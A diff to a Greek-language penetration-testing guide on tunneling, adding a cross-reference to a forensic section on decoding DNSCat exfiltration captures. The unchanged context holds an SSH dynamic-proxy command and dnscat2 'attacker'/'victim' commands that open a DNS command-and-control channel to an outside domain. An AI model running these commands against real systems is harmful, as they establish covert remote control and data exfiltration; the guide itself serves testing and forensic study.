@@ -676,6 +676,8 @@ ssh <user>@1.1.1.2 -C -c blowfish-cbc,arcfour -o CompressionLevel=9 -D 1080
 
 Το Dnscat2 εγκαθιστά ένα κρυπτογραφημένο κανάλι εντολών και ελέγχου μέσω DNS· οι παρακάτω εντολές διακομιστή και πελάτη ακολουθούν την τεκμηριωμένη χρήση του.<sup>[[32]](#references)</sup>
 
+Αν, αντίθετα, έχετε καταγραφή **μη κρυπτογραφημένης εξαγωγής δεδομένων DNSCat**, ανατρέξτε στην ενότητα [Αποκωδικοποίηση PCAP του DNSCat και ανάκτηση ροής](../generic-methodologies-and-resources/basic-forensic-methodology/pcap-inspection/dnscat-exfiltration.md). Αυτή η εγκληματολογική ροή εργασιών έχει διαφορετικές προϋποθέσεις από τη ρύθμιση μιας κρυπτογραφημένης σήραγγας.
+
 ```bash
 attacker> ruby ./dnscat2.rb tunneldomain.com
 victim> ./dnscat2 tunneldomain.com
